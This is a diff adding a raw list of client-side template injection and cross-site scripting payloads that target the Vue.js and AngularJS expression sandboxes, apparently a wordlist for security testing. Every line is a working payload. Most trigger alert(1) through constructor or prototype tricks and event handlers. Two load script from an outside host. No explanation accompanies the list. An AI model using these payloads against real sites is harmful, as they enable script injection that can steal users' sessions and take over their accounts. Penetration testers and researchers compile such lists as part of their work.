@@ -1,0 +1,69 @@
+{{constructor.constructor('alert(1)')()}}
+<div v-html="''.constructor.constructor('alert(1)')()">a</div>
+<x v-html=_c.constructor('alert(1)')()>
+<x v-if=_c.constructor('alert(1)')()>
+{{_c.constructor('alert(1)')()}}
+{{_v.constructor('alert(1)')()}}
+{{_s.constructor('alert(1)')()}}
+<p v-show="_c.constructor`alert(1)`()">
+<x v-on:click='_b.constructor`alert(1)`()'>click</x>
+<x v-bind:a='_b.constructor`alert(1)`()'>
+<x @[_b.constructor`alert(1)`()]>
+<x :[_b.constructor`alert(1)`()]>
+<p v-=_c.constructor`alert(1)`()>
+<x #[_c.constructor`alert(1)`()]>
+<p :=_c.constructor`alert(1)`()>
+{{_b.constructor`alert(1)`()}}
+<x v-bind:is="'script'" src="//14.rs" />
+<x is=script src=//⑭.₨>
+<x @click='_b.constructor`alert(1)`()'>click</x>
+<x title"="&lt;iframe&Tab;onload&Tab;=alert(1)&gt;">
+<x title"="&lt;iframe&Tab;onload&Tab;=setTimeout(/alert(1)/.source)&gt;">
+<xyz<img/src onerror=alert(1)>>
+<svg><svg><b><noscript>&lt;/noscript&gt;&lt;iframe&Tab;onload=setTimeout(/alert(1)/.source)&gt;</noscript></b></svg>
+<a @['c\lic\u{6b}']="_c.constructor('alert(1)')()">test</a>
+{{$el.ownerDocument.defaultView.alert(1)}}
+{{$el.innerHTML='\u003cimg src onerror=alert(1)\u003e'}}
+<img src @error=e=$event.path.pop().alert(1)>
+<img src @error=e=$event.composedPath().pop().alert(1)>
+<img src @error=this.alert(1)>
+<svg@load=this.alert(1)>
+<p slot-scope="){}}])+this.constructor.constructor('alert(1)')()})};//">
+{{_openBlock.constructor('alert(1)')()}}
+{{_createBlock.constructor('alert(1)')()}}
+{{_toDisplayString.constructor('alert(1)')()}}
+{{_createVNode.constructor('alert(1)')()}}
+<p v-show=_createBlock.constructor`alert(1)`()>
+<x @[_openBlock.constructor`alert(1)`()]>
+<x @[_capitalize.constructor`alert(1)`()]>
+<x @click=_withCtx.constructor`alert(1)`()>click</x>
+<x @click=$event.view.alert(1)>click</x>
+{{_Vue.h.constructor`alert(1)`()}}
+{{$emit.constructor`alert(1)`()}}
+<teleport to=script:nth-child(2)>alert&lpar;1&rpar;</teleport></div><script></script>
+<component is=script text=alert(1)>
+{{$on.constructor('alert(1)')()}}
+{{a='constructor';b={};a.sub.call.call(b[a].getOwnPropertyDescriptor(b[a].getPrototypeOf(a.sub),a).value,0,'alert(1)')()}}
+{{{}.")));alert(1)//"}}
+{{(_=''.sub).call.call({}[$='constructor'].getOwnPropertyDescriptor(_.__proto__,$).value,0,'alert(1)')()}}
+{{toString.constructor.prototype.toString=toString.constructor.prototype.call;["a","alert(1)"].sort(toString.constructor);}}
+{{!ready && (ready = true) && ( !call ? $$watchers[0].get(toString.constructor.prototype) : (a = apply) && (apply = constructor) && (valueOf = call) && (''+''.toString( 'F = Function.prototype;' + 'F.apply = F.a;' + 'delete F.a;' + 'delete F.valueOf;' + 'alert(1);' )));}}
+{{{}[{toString:[].join,length:1,0:'__proto__'}].assign=[].join;'a'.constructor.prototype.charAt=[].join;$eval('x=alert(1)//');}}
+{{'a'[{toString:false,valueOf:[].join,length:1,0:'__proto__'}].charAt=[].join;$eval('x=alert(1)//');}}
+{{'a'.constructor.prototype.charAt=[].join;$eval('x=alert(1)');}}
+{{'a'.constructor.prototype.charAt=[].join;$eval('x=1} } };alert(1)//');}}
+{{x={'y':''.constructor.prototype};x['y'].charAt=[].join;$eval('x=alert(1)');}}
+{{ c=''.sub.call;b=''.sub.bind;a=''.sub.apply; c.$apply=$apply;c.$eval=b;op=$root.$$phase; $root.$$phase=null;od=$root.$digest;$root.$digest=({}).toString; C=c.$apply(c);$root.$$phase=op;$root.$digest=od; B=C(b,c,b);$evalAsync(" astNode=pop();astNode.type='UnaryExpression'; astNode.operator='(window.X?void0:(window.X=true,alert(1)))+'; astNode.argument={type:'Identifier',name:'foo'}; "); m1=B($$asyncQueue.pop().expression,null,$root); m2=B(C,null,m1);[].push.apply=m2;a=''.sub; $eval('a(b.c)');[].push.apply=a; }}
+{{c=''.sub.call;b=''.sub.bind;c.$apply=$apply;c.$eval=b;$root.$$phase=null;$root.$digest=$on; C=c.$apply(c);B=C(b,c,b);$evalAsync("astNode=pop();astNode.type='UnaryExpression';astNode.operator='alert(1)';astNode.argument={type:'Identifier'};");m1=$$asyncQueue.pop().expression;m2=B(C,null,m1);[].push.apply=m2;$eval('B(b)');}}
+constructor.constructor('alert(1)')()
+a='constructor';b={};a.sub.call.call(b[a].getOwnPropertyDescriptor(b[a].getPrototypeOf(a.sub),a).value,0,'alert(1)')()
+toString.constructor.prototype.toString=toString.constructor.prototype.call;["a","alert(1)"].sort(toString.constructor)
+{}[['__proto__']]['x']=constructor.getOwnPropertyDescriptor;g={}[['__proto__']]['x'];{}[['__proto__']]['y']=g(''.sub[['__proto__']],'constructor');{}[['__proto__']]['z']=constructor.defineProperty;d={}[['__proto__']]['z'];d(''.sub[['__proto__']],'constructor',{value:false});{}[['__proto__']]['y'].value('alert(1)')()
+{}.")));alert(1)//";
+'a'.constructor.prototype.charAt=[].join;[1]|orderBy:'x=1} } };alert(1)//';
+{y:''.constructor.prototype}.y.charAt=[].join;[1]|orderBy:'x=alert(1)'
+toString().constructor.prototype.charAt=[].join; [1,2]|orderBy:toString().constructor.fromCharCode(120,61,97,108,101,114,116,40,49,41)
+<input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'">
+<input id=x ng-focus=$event.composedPath()|orderBy:'(z=alert)(1)'>
+<div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div>
+<input ng-cut=$event.composedPath()|orderBy:'(y=alert)(1)'>
